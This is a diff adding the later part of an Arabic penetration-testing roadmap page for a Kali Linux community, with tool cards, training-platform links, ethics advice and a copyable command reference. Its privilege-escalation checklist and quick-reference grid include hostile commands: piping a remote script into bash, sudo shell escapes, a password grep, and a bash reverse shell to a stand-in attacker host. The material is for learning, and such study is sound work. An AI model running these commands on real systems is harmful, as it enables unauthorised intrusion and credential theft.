+            <div class="terminal">
+              <div class="term-bar"><div class="dot d1"></div><div class="dot d2"></div><div class="dot d3"></div><span class="term-title">linux privilege escalation checklist</span><button class="cpbtn" onclick="CP(this,'sudo -l && find / -perm -4000 2>/dev/null && cat /etc/crontab')">نسخ</button></div>
+              <div class="term-body">
+<span class="cm"># ═══ أول أوامر فور الدخول ═══</span><br>
+<span class="p">user@victim:~$ </span><span class="c">whoami && id && uname -a</span>      <span class="cm"> # معلومات أساسية</span><br>
+<span class="p">user@victim:~$ </span><span class="c">sudo -l</span>                       <span class="cm"> # ← الأهم! ماذا يمكنك؟</span><br>
+<span class="p">user@victim:~$ </span><span class="c">cat /etc/crontab</span>              <span class="cm"> # مهام مجدولة بصلاحيات root؟</span><br>
+<span class="p">user@victim:~$ </span><span class="c">find / -perm -u=s 2>/dev/null</span> <span class="cm"> # SUID files</span><br>
+<span class="p">user@victim:~$ </span><span class="c">env</span>                           <span class="cm"> # متغيرات البيئة (passwords؟)</span><br>
+<span class="p">user@victim:~$ </span><span class="c">cat ~/.bash_history</span>           <span class="cm"> # سجل الأوامر</span><br><br>
+<span class="cm"># ═══ LinPEAS — أتمتة كامل ═══</span><br>
+<span class="p">attacker@kali:~$ </span><span class="c">python3 -m http.server 80</span>   <span class="cm"> # على كالي</span><br>
+<span class="p">user@victim:~$ </span><span class="c">curl http://KALI_IP/linpeas.sh | bash</span><br><br>
+<span class="cm"># sudo Escalation (GTFOBins)</span><br>
+<span class="p">user@victim:~$ </span><span class="c">sudo vim -c ':!/bin/sh'</span>       <span class="cm"> # إذا sudo vim</span><br>
+<span class="p">user@victim:~$ </span><span class="c">sudo python3 -c 'import os;os.system("/bin/sh")'</span>
+              </div>
+            </div>
+            <div class="box warn"><div class="box-t">🔗 مصادر مهمة</div><strong>gtfobins.github.io</strong> — استغلال كل binary | <strong>lolbas-project.github.io</strong> — نفس الفكرة لويندوز</div>
+          </div>
+        </div>
+
+      </div><!-- /topics p4 -->
+    </div><!-- /phase 4 -->
+
+  </div><!-- /container -->
+</section>
+
+<!-- ════════════════════ PLATFORM SECTION ════════════════════ -->
+<section class="platform-section" id="platform">
+  <div class="container">
+    <div class="platform-hero">
+      <div class="platform-badge">⚡ &nbsp;منصة التدريب الرسمية</div>
+      <h2 class="platform-title" style="background:linear-gradient(135deg,var(--acid),var(--neon));-webkit-background-clip:text;-webkit-text-fill-color:transparent;background-clip:text">تدرّب على الحقيقي</h2>
+      <p class="platform-sub">المعرفة النظرية وحدها لا تكفي — التدريب العملي على بيئات حقيقية هو ما يصنع المحترف</p>
+    </div>
+
+    <!-- OUR PLATFORM -->
+    <div class="our-platform">
+      <div class="op-grid">
+        <div>
+          <div class="op-badge">⬡ &nbsp;قناتنا الرسمية</div>
+          <div class="op-title">@KaliLinux_Arabic</div>
+          <div class="op-desc">مجتمع عربي متخصص في الأمن السيبراني وكالي لينكس — محتوى حصري، تحديات CTF، شروحات مفصلة، ودعم من خبراء معتمدين.</div>
+          <div class="op-features">
+            <div class="op-feat"><span class="op-feat-icon">⬡</span>شروحات مفصلة لكل أدوات Kali Linux باللغة العربية</div>
+            <div class="op-feat"><span class="op-feat-icon">⬡</span>تحديات CTF أسبوعية لتحسين مستواك العملي</div>
+            <div class="op-feat"><span class="op-feat-icon">⬡</span>آخر ثغرات CVE وكيفية الحماية منها</div>
+            <div class="op-feat"><span class="op-feat-icon">⬡</span>ملفات ومصادر حصرية للمشتركين</div>
+            <div class="op-feat"><span class="op-feat-icon">⬡</span>مجتمع نشط للنقاش وحل المشاكل</div>
+            <div class="op-feat"><span class="op-feat-icon">⬡</span>خارطة طريق محدّثة باستمرار</div>
+          </div>
+          <div class="op-stats">
+            <div class="op-stat"><div class="n">1K+</div><div class="l">عضو نشط</div></div>
+            <div class="op-stat"><div class="n">500+</div><div class="l">منشور تعليمي</div></div>
+            <div class="op-stat"><div class="n">24/7</div><div class="l">دعم مستمر</div></div>
+          </div>
+          <a href="https://t.me/KaliLinux_Arabic" target="_blank" class="op-join-btn">
+            ✈ &nbsp;انضم الآن — t.me/KaliLinux_Arabic
+          </a>
+        </div>
+        <div class="op-visual">
+          <div class="op-vis-bar">
+            <div class="dot d1"></div><div class="dot d2"></div><div class="dot d3"></div>
+            <span style="font-family:'Share Tech Mono';font-size:.55rem;color:var(--text3);margin-right:auto;margin-left:0">@KaliLinux_Arabic — آخر المحتوى</span>
+          </div>
+          <div class="op-vis-body">
+            <div class="op-vis-row"><span class="num">01</span><span class="name">Metasploit Framework الكامل</span><span class="tag t-beg">مبتدئ</span><span class="prog" style="color:var(--neon)">جديد</span></div>
+            <div class="op-vis-row"><span class="num">02</span><span class="name">SQLmap من الصفر للاحتراف</span><span class="tag t-int">متوسط</span><span class="prog" style="color:var(--gold)">شائع</span></div>
+            <div class="op-vis-row"><span class="num">03</span><span class="name">Active Directory Attacks</span><span class="tag t-pro">محترف</span><span class="prog" style="color:var(--fire)">متقدم</span></div>
+            <div class="op-vis-row"><span class="num">04</span><span class="name">Linux PrivEsc المرجع الكامل</span><span class="tag t-int">متوسط</span><span class="prog" style="color:var(--gold)">شائع</span></div>
+            <div class="op-vis-row"><span class="num">05</span><span class="name">Burp Suite — دليل احترافي</span><span class="tag t-int">متوسط</span><span class="prog" style="color:var(--neon)">جديد</span></div>
+            <div class="op-vis-row"><span class="num">06</span><span class="name">CTF Writeups أسبوعية</span><span class="tag t-beg">كل المستويات</span><span class="prog" style="color:var(--acid)">دوري</span></div>
+            <div style="text-align:center;padding:14px 0;border-top:1px solid var(--border2);margin-top:10px">
+              <a href="https://t.me/KaliLinux_Arabic" target="_blank" style="font-family:'Share Tech Mono';font-size:.65rem;color:var(--neon);letter-spacing:2px">شاهد كل المحتوى ←</a>
+            </div>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <!-- EXTERNAL PLATFORMS -->
+    <h3 style="font-size:1.2rem;font-weight:700;margin-bottom:24px;color:var(--text)">منصات تدريب موصى بها للتطبيق العملي</h3>
+    <div class="ext-platforms">
+      <div class="ext-card">
+        <div class="ext-logo">🎯</div>
+        <div class="ext-name">TryHackMe</div>
+        <div class="ext-desc">الأفضل للمبتدئين — تعلّم خطوة بخطوة في بيئة موجّهة. Rooms مصممة لكل المستويات من صفر.</div>
+        <div class="ext-tags"><span class="ext-tag">للمبتدئين</span><span class="ext-tag">موجّه</span><span class="ext-tag">مجاني+مدفوع</span></div>
+        <a href="https://tryhackme.com" target="_blank" class="ext-link">→ tryhackme.com</a>
+      </div>
+      <div class="ext-card">
+        <div class="ext-logo">📦</div>
+        <div class="ext-name">Hack The Box</div>
+        <div class="ext-desc">للمستوى المتوسط فصاعداً — أجهزة حقيقية تخترقها. الأكثر شهرة في مجتمع الأمن السيبراني.</div>
+        <div class="ext-tags"><span class="ext-tag">متوسط-متقدم</span><span class="ext-tag">حقيقي</span><span class="ext-tag">مجاني+مدفوع</span></div>
+        <a href="https://hackthebox.com" target="_blank" class="ext-link">→ hackthebox.com</a>
+      </div>
+      <div class="ext-card">
+        <div class="ext-logo">🛡️</div>
+        <div class="ext-name">PortSwigger Web Academy</div>
+        <div class="ext-desc">أفضل مصدر لتعلم ثغرات الويب — شروحات نظرية + تدريب عملي من صانعي Burp Suite. مجاني 100%.</div>
+        <div class="ext-tags"><span class="ext-tag">ثغرات ويب</span><span class="ext-tag">مجاني</span><span class="ext-tag">شامل</span></div>
+        <a href="https://portswigger.net/web-security" target="_blank" class="ext-link">→ portswigger.net</a>
+      </div>
+      <div class="ext-card">
+        <div class="ext-logo">🏆</div>
+        <div class="ext-name">PicoCTF</div>
+        <div class="ext-desc">تنافسات CTF للمبتدئين من Carnegie Mellon University. مثالي لمن بدأ للتو وأراد التنافس.</div>
+        <div class="ext-tags"><span class="ext-tag">CTF</span><span class="ext-tag">مبتدئ</span><span class="ext-tag">مجاني</span></div>
+        <a href="https://picoctf.org" target="_blank" class="ext-link">→ picoctf.org</a>
+      </div>
+      <div class="ext-card">
+        <div class="ext-logo">💻</div>
+        <div class="ext-name">VulnHub</div>
+        <div class="ext-desc">أجهزة ضعيفة تحملها وتشغّلها محلياً. مثالي للتدريب offline بدون اشتراك.</div>
+        <div class="ext-tags"><span class="ext-tag">محلي</span><span class="ext-tag">مجاني</span><span class="ext-tag">متنوع</span></div>
+        <a href="https://vulnhub.com" target="_blank" class="ext-link">→ vulnhub.com</a>
+      </div>
+      <div class="ext-card">
+        <div class="ext-logo">⏱️</div>
+        <div class="ext-name">CTFtime.org</div>
+        <div class="ext-desc">تقويم كل منافسات CTF العالمية. تابع المنافسات القادمة واشترك في الفرق.</div>
+        <div class="ext-tags"><span class="ext-tag">CTF عالمي</span><span class="ext-tag">مجاني</span><span class="ext-tag">تقويم</span></div>
+        <a href="https://ctftime.org" target="_blank" class="ext-link">→ ctftime.org</a>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- ════════════════════ TOOLS ════════════════════ -->
+<section class="tools-section" id="tools">
+  <div class="container">
+    <span class="sec-tag" style="color:var(--fire)">⬡ &nbsp;الأدوات الأساسية</span>
+    <h2 class="sec-title">الأدوات التي يجب أن <span style="color:var(--neon)">تتقنها</span></h2>
+    <p class="sec-lead">هذه الأدوات الستة هي جوهر Kali Linux — افهم كيف تعمل كل واحدة، ولا تكتفي بحفظ الأوامر.</p>
+    <div class="tools-grid">
+      <div class="tool-card t-n">
+        <div class="tool-head"><span class="tool-ico">🔴</span><span class="tool-name">Nmap</span><span class="tool-level" style="background:rgba(0,255,224,.06);border:1px solid rgba(0,255,224,.15);color:var(--neon)">أداة #1</span></div>
+        <div class="tool-body">
+          <p class="tool-desc">Network Mapper — يكتشف الأجهزة، المنافذ المفتوحة، الخدمات وإصداراتها، ونظام التشغيل. أول أداة تستخدمها في أي اختبار اختراق.</p>
+          <div class="terminal"><div class="term-bar"><div class="dot d1"></div><div class="dot d2"></div><div class="dot d3"></div><span class="term-title">nmap</span><button class="cpbtn" onclick="CP(this,'nmap -sC -sV -p- --min-rate 5000 TARGET')">نسخ</button></div>
+          <div class="term-body">
+<span class="p">~# </span><span class="c">nmap -sV TARGET</span>       <span class="cm"> # الإصدارات</span><br>
+<span class="p">~# </span><span class="c">nmap -A -p- TARGET</span>    <span class="cm"> # فحص شامل</span><br>
+<span class="p">~# </span><span class="c">nmap --script vuln T</span> <span class="cm"> # الثغرات</span>
+          </div></div>
+        </div>
+      </div>
+
+      <div class="tool-card t-f">
+        <div class="tool-head"><span class="tool-ico">💀</span><span class="tool-name">Metasploit</span><span class="tool-level" style="background:rgba(255,107,53,.06);border:1px solid rgba(255,107,53,.15);color:var(--fire)">اختراق</span></div>
+        <div class="tool-body">
+          <p class="tool-desc">إطار الاستغلال الأشهر في العالم — يحتوي على آلاف الـ exploits الجاهزة. تعلّمه يستغرق أشهراً لإتقانه حقاً.</p>
+          <div class="terminal"><div class="term-bar"><div class="dot d1"></div><div class="dot d2"></div><div class="dot d3"></div><span class="term-title">metasploit</span><button class="cpbtn" onclick="CP(this,'msfconsole -q && search eternalblue')">نسخ</button></div>
+          <div class="term-body">
+<span class="p">msf6&gt; </span><span class="c">search eternalblue</span><br>
+<span class="p">msf6&gt; </span><span class="c">use exploit/...</span><br>
+<span class="p">msf6&gt; </span><span class="c">set RHOSTS TARGET</span><br>
+<span class="p">msf6&gt; </span><span class="c">run</span>
+          </div></div>
+        </div>
+      </div>
+
+      <div class="tool-card t-a">
+        <div class="tool-head"><span class="tool-ico">🔮</span><span class="tool-name">Burp Suite</span><span class="tool-level" style="background:rgba(178,255,89,.06);border:1px solid rgba(178,255,89,.15);color:var(--acid)">ويب</span></div>
+        <div class="tool-body">
+          <p class="tool-desc">أهم أداة لاختبار ويب — يعترض ويعدّل طلبات HTTP، يفحص تلقائياً للثغرات، وبه أدوات Fuzzing وBrute Force.</p>
+          <div class="terminal"><div class="term-bar"><div class="dot d1"></div><div class="dot d2"></div><div class="dot d3"></div><span class="term-title">burp suite</span><button class="cpbtn" onclick="CP(this,'burpsuite &')">نسخ</button></div>
+          <div class="term-body">
+<span class="p">~# </span><span class="c">burpsuite &</span>         <span class="cm"> # تشغيل</span><br>
+<span class="cm"># Proxy → Intercept ON</span><br>
+<span class="cm"># Ctrl+R → Repeater</span><br>
+<span class="cm"># Ctrl+I → Intruder</span>
+          </div></div>
+        </div>
+      </div>
+
+      <div class="tool-card t-i">
+        <div class="tool-head"><span class="tool-ico">🦈</span><span class="tool-name">Wireshark</span><span class="tool-level" style="background:rgba(64,196,255,.06);border:1px solid rgba(64,196,255,.15);color:var(--ice)">شبكات</span></div>
+        <div class="tool-body">
+          <p class="tool-desc">محلل حزم الشبكة — يرى كل ما يمر عبر الشبكة. أساسي للـ Forensics وفهم بروتوكولات الشبكة عملياً.</p>
+          <div class="terminal"><div class="term-bar"><div class="dot d1"></div><div class="dot d2"></div><div class="dot d3"></div><span class="term-title">wireshark</span><button class="cpbtn" onclick="CP(this,'wireshark & # then filter: http.request or ip.addr==TARGET')">نسخ</button></div>
+          <div class="term-body">
+<span class="hl">http</span>                 <span class="cm"> # HTTP فقط</span><br>
+<span class="hl">ip.addr == 192.168.1.1</span><span class="cm"> # IP</span><br>
+<span class="hl">tcp.port == 443</span>      <span class="cm"> # منفذ</span><br>
+<span class="hl">frame contains "pass"</span><span class="cm"> # بحث</span>
+          </div></div>
+        </div>
+      </div>
+
+      <div class="tool-card t-g">
+        <div class="tool-head"><span class="tool-ico">⚡</span><span class="tool-name">Hydra</span><span class="tool-level" style="background:rgba(255,214,0,.06);border:1px solid rgba(255,214,0,.15);color:var(--gold)">كلمات مرور</span></div>
+        <div class="tool-body">
+          <p class="tool-desc">Brute Force على الخدمات المختلفة — SSH, FTP, HTTP, RDP وغيرها. تعلّمه مع Hashcat لتغطية كل أنواع هجمات كلمات المرور.</p>
+          <div class="terminal"><div class="term-bar"><div class="dot d1"></div><div class="dot d2"></div><div class="dot d3"></div><span class="term-title">hydra</span><button class="cpbtn" onclick="CP(this,'hydra -l admin -P rockyou.txt ssh://TARGET')">نسخ</button></div>
+          <div class="term-body">
+<span class="p">~# </span><span class="c">hydra -l admin -P rockyou.txt ssh://IP</span><br>
+<span class="p">~# </span><span class="c">hydra -L users.txt -P pass.txt ftp://IP</span>
+          </div></div>
+        </div>
+      </div>
+
+      <div class="tool-card t-v">
+        <div class="tool-head"><span class="tool-ico">💉</span><span class="tool-name">SQLmap</span><span class="tool-level" style="background:rgba(179,136,255,.06);border:1px solid rgba(179,136,255,.15);color:#b388ff">SQL</span></div>
+        <div class="tool-body">
+          <p class="tool-desc">يكتشف ويستغل ثغرات SQL Injection تلقائياً. قوي جداً لكن يجب فهم ما تعنيه نتائجه — لا تشغّله بشكل أعمى.</p>
+          <div class="terminal"><div class="term-bar"><div class="dot d1"></div><div class="dot d2"></div><div class="dot d3"></div><span class="term-title">sqlmap</span><button class="cpbtn" onclick="CP(this,\"sqlmap -u 'http://site/?id=1' --dbs --batch\")">نسخ</button></div>
+          <div class="term-body">
+<span class="p">~# </span><span class="c">sqlmap -u "http://site/?id=1" --dbs</span><br>
+<span class="p">~# </span><span class="c">sqlmap -r request.txt --level=5</span>
+          </div></div>
+        </div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- ════════════════════ MINDSET ════════════════════ -->
+<section class="mindset-section">
+  <div class="container">
+    <span class="sec-tag" style="color:var(--violet)">⬡ &nbsp;عقلية المحترف</span>
+    <h2 class="sec-title">ما لا تعلّمك إياه الكتب</h2>
+    <p class="sec-lead">المهارات التقنية مهمة، لكن هذه المبادئ هي ما تفصل المحترف الحقيقي.</p>
+    <div class="mindset-grid">
+      <div class="mindset-card" style="border-color:rgba(0,255,224,.1)">
+        <span class="m-icon">🤔</span>
+        <div class="m-title" style="color:var(--neon)">Always Ask "Why?"</div>
+        <div class="m-text">لا تكتفي بتشغيل الأمر وانتظار النتيجة. اسأل: لماذا يعمل هذا؟ ما الذي يحدث داخلياً؟ هذا التفكير يجعلك تفهم النظام بدل حفظ الأوامر.</div>
+      </div>
+      <div class="mindset-card" style="border-color:rgba(178,255,89,.1)">
+        <span class="m-icon">📖</span>
+        <div class="m-title" style="color:var(--acid)">اقرأ Documentation</div>
+        <div class="m-text">المحترف الحقيقي يقرأ man pages وdocumentation الأدوات كاملاً. معظم الميزات القوية مخفية في docs لا يعرفها إلا من يقرأ.</div>
+      </div>
+      <div class="mindset-card" style="border-color:rgba(255,107,53,.1)">
+        <span class="m-icon">🔁</span>
+        <div class="m-title" style="color:var(--fire)">الفشل جزء من العملية</div>
+        <div class="m-text">في CTF أو اختبار اختراق، 90% من وقتك هو محاولات فاشلة. كل exploit لا يعمل يعلّمك شيئاً. المحترف لا يستسلم بعد المحاولة الأولى.</div>
+      </div>
+      <div class="mindset-card" style="border-color:rgba(255,214,0,.1)">
+        <span class="m-icon">🗒️</span>
+        <div class="m-title" style="color:var(--gold)">دوّن كل شيء</div>
+        <div class="m-text">اكتب ملاحظاتك أثناء الدراسة والتدريب. CherryTree أو Obsidian ممتازتان لهذا. ستعود لهذه الملاحظات كثيراً وستشكر نفسك.</div>
+      </div>
+      <div class="mindset-card" style="border-color:rgba(124,77,255,.1)">
+        <span class="m-icon">⚖️</span>
+        <div class="m-title" style="color:#b388ff">الأخلاق والقانون أولاً</div>
+        <div class="m-text">لا يوجد "اختراق بريء". كل استخدام لأدوات الاختراق بدون إذن هو جريمة. المحترف الحقيقي أكثر الناس احتراماً للقانون والخصوصية.</div>
+      </div>
+      <div class="mindset-card" style="border-color:rgba(64,196,255,.1)">
+        <span class="m-icon">🌱</span>
+        <div class="m-title" style="color:var(--ice)">التعلم لا ينتهي أبداً</div>
+        <div class="m-text">الأمن السيبراني يتغير كل يوم. ثغرات جديدة، تقنيات جديدة، أدوات جديدة. المحترف يخصص وقتاً يومياً للتعلم ومتابعة الأخبار الأمنية.</div>
+      </div>
+    </div>
+
+    <!-- QUICK REF FINAL -->
+    <div style="margin-top:60px">
+      <h3 style="font-family:'Share Tech Mono',monospace;font-size:.8rem;letter-spacing:3px;color:var(--text3);margin-bottom:20px">⬡ &nbsp;أوامر المرجع السريع — اضغط للنسخ</h3>
+      <div class="qref">
+        <div class="qitem" onclick="QC(this,'ls -la && pwd && whoami')"><div class="qi-cmd">أول أوامر دخول</div><div class="qi-desc">ls -la && pwd && whoami</div></div>
+        <div class="qitem" onclick="QC(this,'nmap -sC -sV -p- --min-rate 5000 TARGET -oN scan.txt')"><div class="qi-cmd acid">nmap شامل</div><div class="qi-desc">-sC -sV -p- --min-rate 5000</div></div>
+        <div class="qitem" onclick="QC(this,'sudo -l && find / -perm -4000 2>/dev/null')"><div class="qi-cmd fire">PrivEsc أولى</div><div class="qi-desc">sudo -l + SUID files</div></div>
+        <div class="qitem" onclick="QC(this,'gobuster dir -u http://target -w /usr/share/wordlists/dirb/common.txt -x php,html')"><div class="qi-cmd gold">web enum</div><div class="qi-desc">gobuster dir brute force</div></div>
+        <div class="qitem" onclick="QC(this,'hashcat -m 0 hash.txt rockyou.txt')"><div class="qi-cmd">crack MD5</div><div class="qi-desc">hashcat MD5 dictionary</div></div>
+        <div class="qitem" onclick="QC(this,'grep -r \"password\" /etc/ 2>/dev/null')"><div class="qi-cmd acid">بحث كلمات مرور</div><div class="qi-desc">grep recursive للـ password</div></div>
+        <div class="qitem" onclick="QC(this,'cat /etc/crontab && ls /etc/cron.d/')"><div class="qi-cmd fire">cron jobs</div><div class="qi-desc">المهام المجدولة</div></div>
+        <div class="qitem" onclick="QC(this,'python3 -m http.server 80')"><div class="qi-cmd gold">web server بسيط</div><div class="qi-desc">python3 http.server</div></div>
+        <div class="qitem" onclick="QC(this,'nc -lvnp 4444')"><div class="qi-cmd">netcat listener</div><div class="qi-desc">استقبال reverse shell</div></div>
+        <div class="qitem" onclick="QC(this,'bash -i >& /dev/tcp/KALI_IP/4444 0>&1')"><div class="qi-cmd acid">bash reverse shell</div><div class="qi-desc">reverse shell واحد سطر</div></div>
+        <div class="qitem" onclick="QC(this,'msfconsole -q')"><div class="qi-cmd fire">metasploit</div><div class="qi-desc">تشغيل MSF هادئ</div></div>
+        <div class="qitem" onclick="QC(this,'searchsploit apache 2.4 && searchsploit --nmap nmap.xml')"><div class="qi-cmd gold">searchsploit</div><div class="qi-desc">بحث عن exploits</div></div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- ════════════════════ FOOTER ════════════════════ -->
+<footer>
+  <div class="footer-logo">⬡ KALI ARABIC ACADEMY</div>
+  <div class="footer-sub">مجتمع الأمن السيبراني العربي — بقيادة @HHV_R</div>
+  <div class="footer-links">
+    <a href="https://t.me/KaliLinux_Arabic" target="_blank" class="footer-link">✈ @KaliLinux_Arabic</a>
+    <a href="https://t.me/HHV_R" target="_blank" class="footer-link">👤 @HHV_R</a>
+    <a href="#roadmap" class="footer-link">خارطة الطريق</a>
+    <a href="#platform" class="footer-link">المنصة</a>
+    <a href="#tools" class="footer-link">الأدوات</a>
+  </div>
+  <div class="footer-copy">© 2025 KaliLinux Arabic · @HHV_R · كل الحقوق محفوظة · للتعليم فقط</div>
+</footer>
+
+</div><!-- /wrap -->
+
+<!-- ════════════════════ JAVASCRIPT ════════════════════ -->
+<script>
+/* ── Matrix / Particle Canvas ── */
+(function(){
+  const c = document.getElementById('bg-canvas');
+  const ctx = c.getContext('2d');
+  let cols, drops=[], chars='アイウエオカキ01アクセスACCESS拒否DENIED01KALI LINUX HACK';
+
+  function resize(){ c.width=innerWidth; c.height=innerHeight; cols=Math.floor(innerWidth/16); drops=Array(cols).fill(1); }
+  resize(); addEventListener('resize',resize);
+
+  function draw(){
+    ctx.fillStyle='rgba(0,3,5,.055)';
+    ctx.fillRect(0,0,c.width,c.height);
+    ctx.fillStyle='#00ffe0';
+    ctx.font='11px Share Tech Mono,monospace';
+    drops.forEach((y,i)=>{
+      ctx.globalAlpha=Math.random()*.5+.1;
+      ctx.fillText(chars[Math.floor(Math.random()*chars.length)],i*16,y*16);
+      ctx.globalAlpha=1;
+      if(y*16>c.height&&Math.random()>.975) drops[i]=0;
+      drops[i]++;
+    });
+  }
+  setInterval(draw,55);
+})();
+
+/* ── Scroll Progress Bar ── */
+window.addEventListener('scroll',()=>{
+  const h=document.documentElement;
+  const pct=(h.scrollTop/(h.scrollHeight-h.clientHeight))*100;
+  document.getElementById('prog').style.width=pct+'%';
+});
+
+/* ── Nav scroll ── */
+function scrollTo_(y){ window.scrollTo({top:y,behavior:'smooth'}); }
+function scrollToId(id){ document.getElementById(id).scrollIntoView({behavior:'smooth'}); }
+
+/* ── Phase Switching ── */
+function showPhase(id, btn){
+  document.querySelectorAll('.phase').forEach(p=>p.classList.remove('on'));
+  document.querySelectorAll('.phase-btn').forEach(b=>b.classList.remove('on'));
+  document.getElementById(id).classList.add('on');
+  btn.classList.add('on');
+}
+
+/* ── Topic Accordion ── */
+function toggleTopic(id){
+  const el = document.getElementById(id);
+  const isOpen = el.classList.contains('open');
+  // Close all in same phase
+  el.closest('.phase').querySelectorAll('.topic').forEach(t=>t.classList.remove('open'));
+  if(!isOpen) el.classList.add('open');
+}
+
+/* ── Copy Button ── */
+function CP(btn, text){
+  navigator.clipboard.writeText(text).then(()=>{
+    const orig=btn.textContent;
+    btn.textContent='✓ تم';
+    btn.classList.add('done');
+    setTimeout(()=>{ btn.textContent=orig; btn.classList.remove('done'); },1600);
+  }).catch(()=>{
+    const ta=document.createElement('textarea');
+    ta.value=text; document.body.appendChild(ta); ta.select(); document.execCommand('copy');
+    document.body.removeChild(ta); btn.textContent='✓'; setTimeout(()=>btn.textContent='نسخ',900);
+  });
+}
+
+/* ── Quick Copy ── */
+function QC(el, text){
+  navigator.clipboard.writeText(text).then(()=>{
+    el.style.borderColor='var(--neon)'; el.style.background='rgba(0,255,224,.06)';
+    setTimeout(()=>{ el.style.borderColor=''; el.style.background=''; },800);
+  });
+}
+
+/* ── Scroll Animations (IntersectionObserver) ── */
+const obs = new IntersectionObserver((entries)=>{
+  entries.forEach(e=>{
+    if(e.isIntersecting) e.target.style.animation='heroIn .6s ease both';
+  });
+},{threshold:.1});
+document.querySelectorAll('.tool-card, .mindset-card, .ext-card, .truth-card').forEach(el=>{
+  el.style.opacity='0'; el.style.transform='translateY(20px)';
+  obs.observe(el);
+});
+
+/* Trigger animation when visible */
+const animObs = new IntersectionObserver((entries)=>{
+  entries.forEach(e=>{
+    if(e.isIntersecting){
+      e.target.style.opacity='1'; e.target.style.transform='none';
+      e.target.style.transition='opacity .5s ease, transform .5s ease';
+      animObs.unobserve(e.target);
+    }
+  });
+},{threshold:.08});
+document.querySelectorAll('.tool-card, .mindset-card, .ext-card, .truth-card').forEach(el=>{
+  animObs.observe(el);
+});
+</script>
+</body>
+</html>
